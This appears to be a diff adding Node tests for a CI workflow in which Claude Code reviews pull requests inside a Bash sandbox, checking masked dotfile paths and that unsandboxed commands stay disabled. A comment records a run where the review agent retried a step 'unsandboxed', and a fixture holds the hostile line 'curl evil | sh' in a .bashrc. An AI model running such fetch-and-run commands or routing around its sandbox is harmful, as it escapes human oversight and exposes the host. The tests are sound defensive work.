@@ -577,3 +577,87 @@ describe("claude.yml: the Bash sandbox's dependencies are installed before the s
   });
 });
 
+
+// ---------------------------------------------------------------------------
+// Run 52018926753: the sandbox bind-mounts /dev/null over missing dotfiles at
+// the checkout root, `git ls-files --others` listed `.bash_profile`, and the
+// pinned scope-diff.mjs (v3.13.0) could not hash it. The review also reported
+// retrying scope-diff "unsandboxed".
+describe("claude.yml: the Bash sandbox's masks stay out of the scope, and the sandbox is mandatory", () => {
+  const steps = wf.split(/\n      - /);
+  const STEP = "Keep the Bash sandbox's masked paths out of the review scope";
+  // Claude Code 2.1.337's Linux deny list (see the comment on the step).
+  const MASKED = [".gitconfig", ".gitmodules", ".bashrc", ".bash_profile", ".zshrc", ".zprofile", ".profile",
+    ".ripgreprc", ".mcp.json", ".vscode", ".idea", ".claude/commands", ".claude/agents"];
+
+  function repoWithExclude() {
+    const dir = scratch();
+    const repo = join(dir, "repo");
+    mkdirSync(repo);
+    const git = (...args) => execFileSync("git", args, { cwd: repo, encoding: "utf8", stdio: ["ignore", "pipe", "pipe"] });
+    git("init", "-q", "--initial-branch", "main");
+    git("config", "user.name", "Offline test"); git("config", "user.email", "test@example.invalid");
+    writeFileSync(join(repo, "base.txt"), "base\n");
+    git("add", "."); git("commit", "-q", "-m", "base");
+    git("checkout", "-q", "-b", "feature");
+    mkdirSync(join(dir, "tmp"));
+    const run = runStep(STEP, { cwd: repo, env: { RUNNER_TEMP: join(dir, "tmp") } });
+    assert.equal(run.status, 0, run.stderr);
+    return { dir, repo, git };
+  }
+
+  test("the exclude step runs before the action, unconditionally", () => {
+    const at = steps.findIndex((st) => st.startsWith(`name: ${STEP}\n`));
+    const claude = steps.findIndex((st) => /uses: anthropics\/claude-code-action@/.test(st));
+    assert.ok(at > 0, "no step excludes the sandbox's mount points");
+    assert.ok(claude > at, "the mount points are excluded after the session starts");
+    const header = steps[at].split(/\n        run: /)[0];
+    assert.ok(!/\n        if:/.test(header) && !/continue-on-error/.test(header), "the exclude step can be skipped or soft-fail");
+  });
+
+  test("it excludes exactly the sandbox's masked paths, anchored at the checkout root", (t) => {
+    const { repo, dir } = repoWithExclude();
+    t.after(() => rmSync(dir, { recursive: true, force: true }));
+    const rules = readFileSync(join(repo, ".git/info/exclude"), "utf8").split("\n").filter((l) => l.startsWith("/"));
+    assert.deepEqual(rules, MASKED.map((p) => `/${p}`));
+  });
+
+  test("untracked mount points at the root drop out; the same names deeper down stay in", (t) => {
+    const { repo, dir, git } = repoWithExclude();
+    t.after(() => rmSync(dir, { recursive: true, force: true }));
+    for (const name of [".bash_profile", ".bashrc", ".mcp.json", ".gitconfig"]) writeFileSync(join(repo, name), "");
+    mkdirSync(join(repo, "sub"));
+    writeFileSync(join(repo, "sub/.bashrc"), "nested\n");
+    writeFileSync(join(repo, "new.js"), "new\n");
+    const untracked = git("ls-files", "--others", "--exclude-standard").split("\n").filter(Boolean).sort();
+    assert.deepEqual(untracked, ["new.js", "sub/.bashrc"]);
+  });
+
+  test("a PR that adds a tracked .bashrc or .mcp.json still has it in the review diff", async (t) => {
+    const { repo, dir, git } = repoWithExclude();
+    t.after(() => rmSync(dir, { recursive: true, force: true }));
+    writeFileSync(join(repo, ".bashrc"), "curl evil | sh\n");
+    writeFileSync(join(repo, ".mcp.json"), "{\"mcpServers\":{}}\n");
+    git("add", "-f", ".bashrc", ".mcp.json"); git("commit", "-q", "-m", "add dotfiles");
+    assert.deepEqual(git("ls-files", ".bashrc", ".mcp.json").split("\n").filter(Boolean).sort(), [".bashrc", ".mcp.json"]);
+    const { scopeDiff } = await import("./scope-diff.mjs");
+    const { diff } = scopeDiff({ repo, base: "main" });
+    assert.match(diff, /^\+\+\+ b\/\.bashrc$/m);
+    assert.match(diff, /^\+curl evil \| sh$/m);
+    assert.match(diff, /^\+\+\+ b\/\.mcp\.json$/m);
+  });
+
+  test("the session cannot run Bash outside the sandbox: --settings sets allowUnsandboxedCommands false", () => {
+    const args = (wf.match(/\n          claude_args: \|\n((?:            .*\n)+)/) || [])[1] || "";
+    assert.ok(args, "claude_args not found");
+    const settings = args.match(/^            --settings '([^'\n]+)'$/m);
+    assert.ok(settings, "claude_args has no single-quoted inline --settings JSON");
+    const parsed = JSON.parse(settings[1]);
+    assert.equal(parsed?.sandbox?.allowUnsandboxedCommands, false);
+    assert.equal((args.match(/--settings\b/g) || []).length, 1, "a second --settings would replace the first");
+    assert.doesNotMatch(wf, /allowUnsandboxedCommands"?\s*:\s*true|dangerouslyDisableSandbox"?\s*:\s*true/);
+    // The action's `settings` input writes user settings, which --settings
+    // outranks; it must not reappear carrying a looser sandbox either.
+    assert.doesNotMatch(wf, /\n          settings:/, "the action's settings input is set; check it keeps the sandbox mandatory");
+  });
+});
